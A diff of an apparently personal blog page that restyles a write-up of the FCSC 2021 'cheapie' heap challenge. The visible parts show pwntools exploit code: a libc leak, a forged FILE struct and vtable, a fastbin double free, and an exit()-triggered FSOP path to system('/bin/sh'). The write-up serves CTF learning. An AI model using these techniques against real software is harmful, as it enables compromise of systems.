@@ -1,3 +1,4 @@
+<!-- heavily inspired by tmp0ut, un1fuzz -->
 <!DOCTYPE html>
 <html lang="en">
 <head>
@@ -5,466 +6,10 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>FCSC 2021 - cheapie | Achilla</title>
     
-    <meta name="description" content="FCSC 2021 - pwn - cheapie - medium">
+    <meta name="description" content="    ~ FCSC 2021 - cheapie ~">
     <link rel="stylesheet" href="/assets/css/style.css">
 </head>
 <body id="top">
-    <div class="scanlines" aria-hidden="true"></div>
-    <div class="wisp wisp-left" aria-hidden="true">
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 41%; animation-delay: -11s; animation-duration: 14s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 86%; animation-delay: -5s; animation-duration: 17s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 23%; animation-delay: -16s; animation-duration: 13s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 81%; animation-delay: -10s; animation-duration: 16s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 5%; animation-delay: -4s; animation-duration: 12s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 76%; animation-delay: -15s; animation-duration: 15s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 79%; animation-delay: -9s; animation-duration: 11s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 71%; animation-delay: -3s; animation-duration: 14s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 61%; animation-delay: -14s; animation-duration: 17s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 66%; animation-delay: -8s; animation-duration: 13s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 43%; animation-delay: -2s; animation-duration: 16s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 87%; animation-delay: -13s; animation-duration: 12s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 25%; animation-delay: -7s; animation-duration: 15s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 82%; animation-delay: -1s; animation-duration: 11s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 7%; animation-delay: -12s; animation-duration: 14s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 77%; animation-delay: -6s; animation-duration: 17s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 81%; animation-delay: -0s; animation-duration: 13s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 72%; animation-delay: -11s; animation-duration: 16s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 63%; animation-delay: -5s; animation-duration: 12s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 67%; animation-delay: -16s; animation-duration: 15s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 45%; animation-delay: -10s; animation-duration: 11s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 87%; animation-delay: -4s; animation-duration: 14s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 27%; animation-delay: -15s; animation-duration: 17s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 82%; animation-delay: -9s; animation-duration: 13s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 9%; animation-delay: -3s; animation-duration: 16s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 77%; animation-delay: -14s; animation-duration: 12s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 83%; animation-delay: -8s; animation-duration: 15s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 72%; animation-delay: -2s; animation-duration: 11s;">·</span>
-        
-    </div>
-    <div class="wisp wisp-right" aria-hidden="true">
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 41%; animation-delay: -9s; animation-duration: 15s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 25%; animation-delay: -18s; animation-duration: 12s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 23%; animation-delay: -8s; animation-duration: 17s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 20%; animation-delay: -17s; animation-duration: 14s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 5%; animation-delay: -7s; animation-duration: 11s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 15%; animation-delay: -16s; animation-duration: 16s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 79%; animation-delay: -6s; animation-duration: 13s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 10%; animation-delay: -15s; animation-duration: 10s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 61%; animation-delay: -5s; animation-duration: 15s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 5%; animation-delay: -14s; animation-duration: 12s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 43%; animation-delay: -4s; animation-duration: 17s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 26%; animation-delay: -13s; animation-duration: 14s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 25%; animation-delay: -3s; animation-duration: 11s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 21%; animation-delay: -12s; animation-duration: 16s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 7%; animation-delay: -2s; animation-duration: 13s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 16%; animation-delay: -11s; animation-duration: 10s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 81%; animation-delay: -1s; animation-duration: 15s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 11%; animation-delay: -10s; animation-duration: 12s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 63%; animation-delay: -0s; animation-duration: 17s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 6%; animation-delay: -9s; animation-duration: 14s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 45%; animation-delay: -18s; animation-duration: 11s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 26%; animation-delay: -8s; animation-duration: 16s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 27%; animation-delay: -17s; animation-duration: 13s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 21%; animation-delay: -7s; animation-duration: 10s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 9%; animation-delay: -16s; animation-duration: 15s;">·</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 16%; animation-delay: -6s; animation-duration: 12s;">*</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 83%; animation-delay: -15s; animation-duration: 17s;">+</span>
-        
-        
-        
-        
-        
-        
-        
-        <span class="wisp-star" style="left: 11%; animation-delay: -5s; animation-duration: 14s;">·</span>
-        
-    </div>
-
     <div class="terminal">
         <div class="nav">
             <a href="/">[Main]</a>
@@ -474,29 +19,36 @@
         </div>
 
         
-        
-        
-        
-        
-        
-        <pre class="ascii-frame">+------------------------------------------------------------------+
-|                                                                  |
-|                  <span class="glitch-heading">ACHILLA :: FCSC 2021 - CHEAPIE</span>                  |
-|                                                                  |
-|  LOGGED: 2026-07-19                                              |
-|                                                                  |
-+------------------------------------------------------------------+</pre>
-
-        
-        
-        <div class="post-tags">
-            <span class="tag">[x86-64]</span><span class="tag">[heap]</span><span class="tag">[fsop]</span><span class="tag">[glibc-2.23]</span>
+        <div class="ascii-frame">
+            <div class="frame-title">FCSC 2021 - CHEAPIE</div>
+            <div class="frame-rule">====================</div>
         </div>
         
-        <div class="prose">
-            <h2 id="fcsc-2021---pwn---cheapie---medium">FCSC 2021 - pwn - cheapie - medium</h2>
+        
+        <div class="frame-meta">
+            
+            
+            <div>2026-07-19 <span class="category">[PWN]</span> <span class="difficulty">[MEDIUM]</span> <span class="tag">[x86-64]</span> <span class="tag">[heap]</span> <span class="tag">[fsop]</span> <span class="tag">[glibc-2.23]</span></div>
+            
+        </div>
+        
 
-<p>this is another heap challenge which runs on glibc-2.23, we are allowed to malloc chunks, free them and read their contents</p>
+        
+        <div class="prose">
+            <pre class="article-toc">
+    ~ FCSC 2021 - cheapie ~
+
+    <span class="toc-rule">--[ Table of contents</span>
+      <span class="toc-num">1</span> - <a href="#leaking-libc">Leaking libc</a>
+      <span class="toc-num">2</span> - <a href="#forging-a-fake-vtable-and-fake-file-struct">Forging a fake vtable and fake file struct</a>
+      <span class="toc-num">3</span> - <a href="#gaining-aaw-via-fastbin-double-free">Gaining AAW via fastbin double free</a>
+      <span class="toc-num">4</span> - <a href="#triggering-the-exploit-via-exit">Triggering the exploit via exit()</a>
+    <span class="toc-rule">~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~</span>
+</pre>
+
+<p>This is another heap challenge which runs on glibc-2.23, we are allowed to malloc chunks, free them and read their contents</p>
+
+<h3 id="leaking-libc">Leaking libc</h3>
 
 <p>we initially leak a libc pointer via reading an allocating a chunk large enough that when freed lands in the unsorted bin, and when we read its bk/fd pointer to get a leak of the main_arena address (libc address) to then calculate the libc base:</p>
 <div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">chunk0</span> <span class="o">=</span> <span class="nf">malloc</span><span class="p">(</span><span class="mh">0x100</span><span class="p">,</span> <span class="sa">b</span><span class="sh">"</span><span class="s">AAAA</span><span class="sh">"</span><span class="p">)</span>
@@ -507,6 +59,8 @@
 <span class="n">main_arena_leak</span> <span class="o">=</span> <span class="nf">u64</span><span class="p">(</span><span class="n">chunk0_data</span><span class="p">[:</span><span class="mi">8</span><span class="p">])</span>
 <span class="n">libc</span><span class="p">.</span><span class="n">address</span> <span class="o">=</span> <span class="n">main_arena_leak</span> <span class="o">-</span> <span class="mi">88</span> <span class="o">-</span> <span class="p">(</span><span class="n">libc</span><span class="p">.</span><span class="n">sym</span><span class="p">.</span><span class="n">__malloc_hook</span> <span class="o">+</span> <span class="mh">0x10</span><span class="p">)</span>
 </code></pre></div></div>
+
+<h3 id="forging-a-fake-vtable-and-fake-file-struct">Forging a fake vtable and fake file struct</h3>
 
 <p>we then forge a fake vtable and file struct</p>
 
@@ -543,6 +97,8 @@ writing system’s address there means any code path that calls fp-&gt;vtable-&g
 
 </code></pre></div></div>
 
+<h3 id="gaining-aaw-via-fastbin-double-free">Gaining AAW via fastbin double free</h3>
+
 <p>we then after trigger a fastbin double free to get an arbitrary write (we are not allowed to free the same chunk 2 times in a row, however the following bypass works):</p>
 <div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">chunk2</span> <span class="o">=</span> <span class="nf">malloc</span><span class="p">(</span><span class="mh">0x68</span><span class="p">,</span> <span class="sa">b</span><span class="sh">"</span><span class="s">CCCC</span><span class="sh">"</span><span class="p">)</span>
 <span class="n">chunk3</span> <span class="o">=</span> <span class="nf">malloc</span><span class="p">(</span><span class="mh">0x68</span><span class="p">,</span> <span class="sa">b</span><span class="sh">"</span><span class="s">DDDD</span><span class="sh">"</span><span class="p">)</span>
@@ -567,10 +123,12 @@ writing system’s address there means any code path that calls fp-&gt;vtable-&g
 <span class="nf">malloc</span><span class="p">(</span><span class="mh">0x68</span><span class="p">,</span> <span class="nf">p8</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span><span class="o">*</span><span class="p">(</span><span class="mi">35</span><span class="o">-</span><span class="mi">16</span><span class="p">)</span> <span class="o">+</span> <span class="nf">p64</span><span class="p">(</span><span class="n">dummy_file_addr</span><span class="p">))</span>
 </code></pre></div></div>
 
+<h3 id="triggering-the-exploit-via-exit">Triggering the exploit via exit()</h3>
+
 <p>now we exit the program by calling exit() (binary’s menu),
 libc’s exit() path calls _IO_flush_all_lockp(), which walks the linked list rooted at _IO_list_all, flushing every open stream. Since _IO_list_all now points at our fake file struct, the flush logic inspects our crafted _mode/_IO_write_ptr/_IO_write_base fields, decides the stream needs flushing, and calls fp-&gt;vtable-&gt;__overflow(fp, EOF). That’s our hijacked vtable entry: system(fp) and fp’s bytes are “/bin/sh\0” which leads us to getting a shell</p>
 
-<p>final solve script:</p>
+<p>~ solve.py</p>
 <div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">from</span> <span class="n">pwn</span> <span class="kn">import</span> <span class="o">*</span>
 
 <span class="n">elf</span> <span class="o">=</span> <span class="nc">ELF</span><span class="p">(</span><span class="sh">'</span><span class="s">./cheapie_patched</span><span class="sh">'</span><span class="p">)</span>
@@ -666,6 +224,7 @@ libc’s exit() path calls _IO_flush_all_lockp(), which walks the linked list ro
 
     <div class="footer">
         <a href="#top">[EOF / BACK TO TOP]</a>
+        <span>[heavily inspired by tmp0ut, un1fuzz]</span>
     </div>
 </body>
 </html>
